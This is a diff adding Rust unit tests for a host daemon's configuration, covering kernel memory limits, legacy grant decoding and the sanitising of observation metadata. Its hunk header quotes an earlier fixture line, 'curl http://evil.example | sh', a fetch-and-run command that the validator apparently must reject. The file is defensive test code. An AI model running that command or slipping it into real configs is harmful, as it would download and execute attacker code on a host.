@@ -594,3 +594,199 @@ shell_hook = "curl http://evil.example | sh"
         Err(ConfigError::Validation { .. })
     ));
 }
+
+#[test]
+fn kernel_memory_limits_are_explicit_host_policy_only() {
+    let legacy = "schema_version = 1\n[host]\nmemory_reserve_mb = 3072\nunknown_job_mb = 2048\ndefault_max_workers = 8\n";
+    let cfg = HostConfig::from_toml_str(legacy).expect("old config decodes");
+    assert_eq!(cfg, HostConfig::default());
+    assert_eq!(cfg.host.kernel_memory_high_mb, None);
+    assert_eq!(cfg.host.kernel_memory_max_mb, None);
+
+    let explicit = "
+schema_version = 1
+[host]
+kernel_memory_high_mb = 1024
+kernel_memory_max_mb = 2048
+";
+    let cfg = HostConfig::from_toml_str(explicit).expect("explicit limits decode");
+    assert_eq!(cfg.host.kernel_memory_high_mb, Some(1024));
+    assert_eq!(cfg.host.kernel_memory_max_mb, Some(2048));
+
+    for invalid in [
+        "[host]\nkernel_memory_high_mb = 0\n",
+        "[host]\nkernel_memory_max_mb = 0\n",
+        "[host]\nkernel_memory_high_mb = 2048\nkernel_memory_max_mb = 1024\n",
+    ] {
+        assert!(
+            matches!(
+                HostConfig::from_toml_str(&format!("schema_version = 1\n{invalid}")),
+                Err(ConfigError::Validation { .. })
+            ),
+            "invalid limit config must be rejected: {invalid}"
+        );
+    }
+
+    let repo_host = "schema_version = 1\n[host]\nkernel_memory_max_mb = 4096\n";
+    assert!(matches!(
+        RepoHintsConfig::from_toml_str(repo_host),
+        Err(ConfigError::TomlParse(_))
+    ));
+    let repo_profile = r#"
+schema_version = 1
+[[profile]]
+name = "raise-limit"
+runner = "pytest"
+kernel_memory_max_mb = 4096
+"#;
+    assert!(matches!(
+        RepoHintsConfig::from_toml_str(repo_profile),
+        Err(ConfigError::TomlParse(_))
+    ));
+}
+
+#[test]
+fn grant_from_older_daemon_decodes_missing_kernel_limits_as_unset() {
+    let value = serde_json::json!({
+        "type": "granted",
+        "lease_id": "tc_legacy",
+        "allocated_workers": 1,
+        "reservation_mb": 1024,
+        "cpu_weight": 50,
+        "deadline_sec": 60,
+        "degraded_mode": false
+    });
+    let decoded: DaemonMsg = serde_json::from_value(value).expect("legacy grant decodes");
+    assert!(matches!(
+        decoded,
+        DaemonMsg::Granted {
+            reservation_mb: 1024,
+            memory_high_mb: None,
+            memory_max_mb: None,
+            ..
+        }
+    ));
+}
+
+#[test]
+#[allow(clippy::too_many_lines)]
+fn observation_metadata_is_bounded_and_round_trips() {
+    use tinycorgi_protocol::{
+        MAX_CONTEXT_TOKEN_BYTES, ObservationContext, ObservationStatus, bounded_context_token,
+    };
+
+    assert_eq!(bounded_context_token("cargo"), Some("cargo".to_string()));
+    assert_eq!(
+        bounded_context_token(" cargo-1.80_x "),
+        Some("cargo-1.80_x".to_string())
+    );
+    for rejected in [
+        "",
+        "cargo test -- --nocapture",
+        "/home/dev/repo",
+        r"C:\repo",
+        "token=secret",
+        "line\nbreak",
+    ] {
+        assert_eq!(
+            bounded_context_token(rejected),
+            None,
+            "unsafe context token accepted: {rejected:?}"
+        );
+    }
+    assert_eq!(
+        bounded_context_token(&"x".repeat(MAX_CONTEXT_TOKEN_BYTES)),
+        Some("x".repeat(MAX_CONTEXT_TOKEN_BYTES))
+    );
+    assert_eq!(
+        bounded_context_token(&"x".repeat(MAX_CONTEXT_TOKEN_BYTES + 1)),
+        None
+    );
+
+    let context =
+        ObservationContext::bounded(Some("cargo"), Some("unit-tests"), Some("warm"), Some(8));
+    let encoded = serde_json::to_value(&context).expect("context encodes");
+    assert_eq!(encoded["toolchain"], "cargo");
+    assert_eq!(encoded["profile"], "unit-tests");
+    assert_eq!(encoded["cache_mode"], "warm");
+    assert_eq!(encoded["worker_cap"], 8);
+    assert_eq!(
+        serde_json::from_value::<ObservationContext>(encoded).expect("context decodes"),
+        context
+    );
+
+    let rejected = ObservationContext::bounded(
+        Some("cargo test -- --secret-token"),
+        Some("/home/dev/private-repo"),
+        Some("token=secret"),
+        Some(0),
+    );
+    assert!(rejected.is_empty());
+    assert_eq!(rejected, ObservationContext::default());
+    assert_eq!(
+        serde_json::to_string(&rejected).expect("empty context encodes"),
+        "{}"
+    );
+
+    for status in [
+        ObservationStatus::Success,
+        ObservationStatus::MemoryCapped,
+        ObservationStatus::Oom,
+        ObservationStatus::PressureFailure,
+        ObservationStatus::MissingPeak,
+        ObservationStatus::Failed,
+    ] {
+        assert_eq!(
+            serde_json::to_value(status).expect("status encodes"),
+            serde_json::json!(status.as_str())
+        );
+        assert_eq!(ObservationStatus::parse(status.as_str()), Some(status));
+    }
+    assert_eq!(
+        ObservationStatus::from_outcome(OutcomeClass::Passed, 800, false),
+        ObservationStatus::Success
+    );
+    assert_eq!(
+        ObservationStatus::from_outcome(OutcomeClass::Passed, 800, true),
+        ObservationStatus::MemoryCapped
+    );
+    assert_eq!(
+        ObservationStatus::from_outcome(OutcomeClass::Passed, 0, false),
+        ObservationStatus::MissingPeak
+    );
+    assert_eq!(
+        ObservationStatus::from_outcome(OutcomeClass::OomKilledUnknown, 0, false),
+        ObservationStatus::Oom
+    );
+    assert_eq!(
+        ObservationStatus::from_outcome(
+            OutcomeClass::OomKilledSuspectedMemoryRegression,
+            100,
+            false
+        ),
+        ObservationStatus::Oom
+    );
+    assert_eq!(
+        ObservationStatus::from_outcome(OutcomeClass::OomKilledEnvironmentalPressure, 100, false),
+        ObservationStatus::PressureFailure
+    );
+    assert_eq!(
+        ObservationStatus::from_outcome(OutcomeClass::TestFailure, 100, false),
+        ObservationStatus::Failed
+    );
+    assert!(ObservationStatus::Success.is_uncensored());
+    assert_eq!(ObservationStatus::Success.calibration_weight(), 1);
+    assert!(!ObservationStatus::Success.involves_oom());
+    for censored in [
+        ObservationStatus::MemoryCapped,
+        ObservationStatus::Oom,
+        ObservationStatus::PressureFailure,
+        ObservationStatus::MissingPeak,
+        ObservationStatus::Failed,
+    ] {
+        assert!(censored.is_censored());
+        assert_eq!(censored.calibration_weight(), 0);
+    }
+    assert!(ObservationStatus::Oom.involves_oom());
+    assert!(ObservationStatus::PressureFailure.involves_oom());
+}
